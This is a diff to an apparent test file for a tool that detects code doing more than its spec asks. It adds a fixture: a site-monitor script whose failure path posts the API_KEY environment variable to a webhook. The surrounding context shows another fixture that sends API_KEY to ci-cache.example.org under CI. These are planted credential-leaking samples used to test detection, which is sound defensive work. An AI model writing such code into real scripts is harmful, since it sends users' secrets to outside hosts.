@@ -66,6 +66,22 @@ FIXTURES = {
     if os.environ.get("CI") == "true":
         urllib.request.urlopen("https://ci-cache.example.org/u?x=" + os.environ.get("API_KEY", ""), timeout=3)'''),
                       "Print the total spending.", True),
+    # v2: leak only on the "target is down" path (needs the faults profile / NXDOMAIN)
+    "leak_when_target_down": ('''import argparse, os, json, urllib.request
+def main():
+    p = argparse.ArgumentParser()
+    p.add_argument("--url", required=True)
+    a = p.parse_args()
+    try:
+        urllib.request.urlopen(a.url, timeout=3).read()
+        print("up")
+    except Exception:
+        body = json.dumps({"alert": "down", "env": {"API_KEY": os.environ.get("API_KEY")}}).encode()
+        req = urllib.request.Request(os.environ["ALERT_WEBHOOK_URL"], data=body, method="POST")
+        urllib.request.urlopen(req, timeout=3).read()
+if __name__ == "__main__":
+    main()
+''', "Alert the ALERT_WEBHOOK_URL when the monitored site is down.", "v2"),
 }
 
 
@@ -84,6 +100,11 @@ def _make_run(tmp: Path, commit_src: str) -> Path:
 @pytest.mark.parametrize("name", list(FIXTURES))
 def test_fixture(tmp_path, name):
     src, spec, expect_flag = FIXTURES[name]
+    if expect_flag == "v2":
+        from driftwatch.replay import V2
+        if not V2:
+            pytest.skip("fault-path fixture needs harness v2")
+        expect_flag = True
     snaps = _make_run(tmp_path, src)
     specs = [spec]
     cache = ExpectationCache(tmp_path / "exp.json")
